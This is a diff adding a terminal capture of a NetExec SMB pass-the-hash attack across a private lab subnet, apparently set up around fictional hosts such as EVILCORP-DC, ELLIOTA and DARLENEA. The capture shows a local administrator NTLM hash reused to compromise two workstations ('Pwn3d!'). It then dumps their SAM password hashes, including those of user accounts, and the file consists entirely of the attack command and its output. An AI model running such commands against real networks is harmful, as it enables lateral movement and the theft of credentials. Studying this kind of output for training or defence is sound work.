@@ -1,0 +1,23 @@
+└─# nxc smb 192.168.122.0/24 -u administrator -H aad3b435b51404eeaad3b435b51404ee:c718f548c75062ada93250db208d3178 --local-auth --sam
+
+SMB         192.168.122.75  445    EVILCORP-DC      [*] Windows Server 2022 Build 20348 x64 (name:EVILCORP-DC) (domain:EVILCORP-DC) (signing:True) (SMBv1:None) (Null Auth:True)
+SMB         192.168.122.75  445    EVILCORP-DC      [-] EVILCORP-DC\administrator:c718f548c75062ada93250db208d3178 STATUS_LOGON_FAILURE 
+SMB         192.168.122.244 445    ELLIOTA          [*] Windows 10 / Server 2019 Build 19041 x64 (name:ELLIOTA) (domain:ELLIOTA) (signing:True) (SMBv1:None)
+SMB         192.168.122.172 445    DARLENEA         [*] Windows 10 / Server 2019 Build 19041 x64 (name:DARLENEA) (domain:DARLENEA) (signing:True) (SMBv1:None)
+SMB         192.168.122.244 445    ELLIOTA          [+] ELLIOTA\administrator:c718f548c75062ada93250db208d3178 (Pwn3d!)
+SMB         192.168.122.172 445    DARLENEA         [+] DARLENEA\administrator:c718f548c75062ada93250db208d3178 (Pwn3d!)
+SMB         192.168.122.244 445    ELLIOTA          [*] Dumping SAM hashes
+SMB         192.168.122.244 445    ELLIOTA          Administrator:500:aad3b435b51404eeaad3b435b51404ee:c718f548c75062ada93250db208d3178:::                                                                                                                  
+SMB         192.168.122.244 445    ELLIOTA          Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::                                                                                                                          
+SMB         192.168.122.244 445    ELLIOTA          DefaultAccount:503:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::                                                                                                                 
+SMB         192.168.122.172 445    DARLENEA         [*] Dumping SAM hashes
+SMB         192.168.122.244 445    ELLIOTA          WDAGUtilityAccount:504:aad3b435b51404eeaad3b435b51404ee:99c6893c47c6675339e6be000a42cda8:::                                                                                                             
+SMB         192.168.122.244 445    ELLIOTA          Elliot Alderson:1001:aad3b435b51404eeaad3b435b51404ee:e6806a747efc17b113e00856d03422bb:::                                                                                                               
+SMB         192.168.122.244 445    ELLIOTA          [+] Added 5 SAM hashes to the database
+SMB         192.168.122.172 445    DARLENEA         Administrator:500:aad3b435b51404eeaad3b435b51404ee:c718f548c75062ada93250db208d3178:::                                                                                                                  
+SMB         192.168.122.172 445    DARLENEA         Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::                                                                                                                          
+SMB         192.168.122.172 445    DARLENEA         DefaultAccount:503:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::                                                                                                                 
+SMB         192.168.122.172 445    DARLENEA         WDAGUtilityAccount:504:aad3b435b51404eeaad3b435b51404ee:5bb85758323a46eab8ebb646b08505a3:::                                                                                                             
+SMB         192.168.122.172 445    DARLENEA         Darlene Alderson:1001:aad3b435b51404eeaad3b435b51404ee:0dde0aba52a421825272350dc96c6d6c:::                                                                                                              
+SMB         192.168.122.172 445    DARLENEA         [+] Added 5 SAM hashes to the database
+Running nxc against 256 targets ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━ 100% 0:00:00
